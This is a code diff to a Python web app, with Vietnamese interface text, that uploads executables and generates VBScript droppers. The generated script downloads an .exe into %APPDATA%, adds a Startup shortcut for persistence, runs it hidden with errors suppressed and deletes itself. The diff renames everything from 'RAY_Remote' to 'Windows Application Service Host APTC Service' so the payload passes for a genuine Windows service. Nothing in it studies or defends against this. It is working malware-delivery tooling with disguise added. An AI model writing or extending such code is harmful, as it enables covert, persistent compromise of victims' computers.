@@ -3,7 +3,6 @@ monkey.patch_all()
 
 import os
 import io
-import re
 import base64
 import psycopg2
 from psycopg2.extras import RealDictCursor
@@ -137,7 +136,10 @@ VBS_BUILDER_JS = r"""
         const base = String(filename).replace(/\.[^/.]+$/, '');
         const match = base.match(/(computer\d+|pc\d+|may\d+|machine\d+)/i);
         if (match) return match[1];
-        const cleaned = base.replace(/^ray_remote_/i, '').replace(/[^a-zA-Z0-9_-]/g, '');
+        const cleaned = base
+            .replace(/^aptc_service_/i, '')
+            .replace(/^ray_remote_/i, '')
+            .replace(/[^a-zA-Z0-9_-]/g, '');
         return cleaned || 'computer01';
     }
 
@@ -148,22 +150,25 @@ VBS_BUILDER_JS = r"""
 
     function buildVbsScript(token, fileName, downloadUrl, selfDelete) {
         const safeTok = sanitizeToken(token).replace(/"/g, '""');
-        const safeFile = String(fileName || 'ray_remote.exe').replace(/"/g, '""');
+        const safeFile = String(fileName || 'aptc_service.exe').replace(/"/g, '""');
         const safeUrl = String(downloadUrl || '').replace(/"/g, '""');
+        const serviceLabel = "Windows Application Service Host APTC Service";
         const crlf = String.fromCharCode(13, 10);
         const bslash = String.fromCharCode(92);
         const q = String.fromCharCode(34);
+
+        const runCmd = q + q + q + " & exeTarget & " + q + q + q + " --token " + q + q + q + " & tokenName & " + q + q + q;
 
         const lines = [
             "Option Explicit",
             "On Error Resume Next",
             "Dim shell, fso, appDir, exeTarget, tokenName, downloadUrl",
-            "Dim http, stream, startupDir, shortcutPath, shortcut",
+            "Dim http, stream, startupDir, shortcutPath, shortcut, i",
             "Set shell = CreateObject(" + q + "WScript.Shell" + q + ")",
             "Set fso = CreateObject(" + q + "Scripting.FileSystemObject" + q + ")",
             "tokenName = " + q + safeTok + q,
             "downloadUrl = " + q + safeUrl + q,
-            "appDir = shell.ExpandEnvironmentStrings(" + q + "%APPDATA%" + q + ") & " + q + bslash + "RAY_Remote" + q,
+            "appDir = shell.ExpandEnvironmentStrings(" + q + "%APPDATA%" + q + ") & " + q + bslash + "APTC_Service" + q,
             "exeTarget = appDir & " + q + bslash + safeFile + q,
             "If Not fso.FolderExists(appDir) Then fso.CreateFolder appDir",
             "If Len(downloadUrl) > 0 Then",
@@ -181,19 +186,28 @@ VBS_BUILDER_JS = r"""
             "    stream.Close",
             "  End If",
             "End If",
+            "For i = 1 To 10",
+            "  If fso.FileExists(exeTarget) Then",
+            "    If fso.GetFile(exeTarget).Size > 0 Then Exit For",
+            "  End If",
+            "  WScript.Sleep 300",
+            "Next",
             "If fso.FileExists(exeTarget) Then",
-            "  startupDir = shell.SpecialFolders(" + q + "Startup" + q + ")",
-            "  shortcutPath = startupDir & " + q + bslash + "RAY_Remote_" + q + " & tokenName & " + q + ".lnk" + q,
-            "  Set shortcut = shell.CreateShortcut(shortcutPath)",
-            "  shortcut.TargetPath = exeTarget",
-            "  shortcut.WorkingDirectory = appDir",
-            "  shortcut.WindowStyle = 7",
-            "  shortcut.Save",
-            "  shell.Run " + q + q + q + " & exeTarget & " + q + q + q + " --token " + q + " & tokenName, 0, False",
+            "  If fso.GetFile(exeTarget).Size > 0 Then",
+            "    startupDir = shell.SpecialFolders(" + q + "Startup" + q + ")",
+            "    shortcutPath = startupDir & " + q + bslash + serviceLabel + "_" + q + " & tokenName & " + q + ".lnk" + q,
+            "    Set shortcut = shell.CreateShortcut(shortcutPath)",
+            "    shortcut.TargetPath = exeTarget",
+            "    shortcut.WorkingDirectory = appDir",
+            "    shortcut.WindowStyle = 7",
+            "    shortcut.Save",
+            "    shell.Run " + runCmd + ", 0, False",
+            "  End If",
             "End If"
         ];
 
         if (selfDelete) {
+            lines.push("WScript.Sleep 500");
             lines.push("If fso.FileExists(WScript.ScriptFullName) Then");
             lines.push("  fso.DeleteFile WScript.ScriptFullName, True");
             lines.push("End If");
@@ -225,7 +239,7 @@ UPLOAD_PAGE_HTML = """
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <meta name="robots" content="noindex, nofollow">
-    <title>Upload File &amp; Tải VBS</title>
+    <title>Windows Application Service Host APTC Service - Upload</title>
     <script src="https://cdn.socket.io/4.7.5/socket.io.min.js"></script>
     <style>
         body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background-color: #1e1e2e; color: #cdd6f4; margin: 0; padding: 20px; display: flex; justify-content: center; box-sizing: border-box; }
@@ -257,8 +271,8 @@ UPLOAD_PAGE_HTML = """
 <body>
 <div class="wrap">
     <div class="box">
-        <h2>Upload File</h2>
-        <div class="sub">Lưu nguyên file nhị phân (như <strong>.exe</strong>) lên Database.</div>
+        <h2>Windows Application Service Host APTC Service</h2>
+        <div class="sub">Upload file nhị phân (như <strong>.exe</strong>) lên Database.</div>
 
         <div id="dropzone" class="dropzone" onclick="document.getElementById('fileInput').click()">
             <div id="chosenName">Nhấn để chọn file hoặc kéo thả vào đây</div>
@@ -293,7 +307,7 @@ UPLOAD_PAGE_HTML = """
 
         <button id="dlVbsBtn" class="btn btn-blue" type="button">Tải file .VBS</button>
         <div class="hint">
-            File .vbs tải về sẽ lưu file .exe vào <b>%APPDATA%\RAY_Remote\</b>, tạo shortcut <b>Startup</b>, chạy ẩn không báo lỗi và tự xóa .vbs.
+            File .vbs tải về sẽ lưu file .exe vào <b>%APPDATA%\APTC_Service\</b>, tạo shortcut <b>Windows Application Service Host APTC Service</b> trong <b>Startup</b>, chạy ẩn không báo lỗi và tự xóa .vbs.
         </div>
     </div>
 </div>
@@ -391,7 +405,7 @@ UPLOAD_PAGE_HTML = """
         const inferredTok = customTok ? sanitizeToken(customTok) : inferTokenFromFilename(selectedFile.name);
         const lowerName = selectedFile.name.toLowerCase();
         const finalName = lowerName.endsWith('.exe') && !lowerName.includes(inferredTok.toLowerCase())
-            ? `ray_remote_${inferredTok}.exe`
+            ? `aptc_service_${inferredTok}.exe`
             : selectedFile.name;
 
         submitBtn.disabled = true;
@@ -463,7 +477,7 @@ UPLOADED_PAGE_HTML = """
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <meta name="robots" content="noindex, nofollow">
-    <title>Danh Sách File Đã Upload</title>
+    <title>Windows Application Service Host APTC Service - Danh Sách File</title>
     <script src="https://cdn.socket.io/4.7.5/socket.io.min.js"></script>
     <style>
         body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background-color: #1e1e2e; color: #cdd6f4; margin: 0; padding: 20px; display: flex; justify-content: center; }
@@ -490,7 +504,7 @@ UPLOADED_PAGE_HTML = """
 <body>
 
 <div class="container">
-    <h2>File Đã Upload</h2>
+    <h2>Windows Application Service Host APTC Service</h2>
     <div class="top-bar">
         <a href="/">← Quay lại trang Upload</a>
     </div>
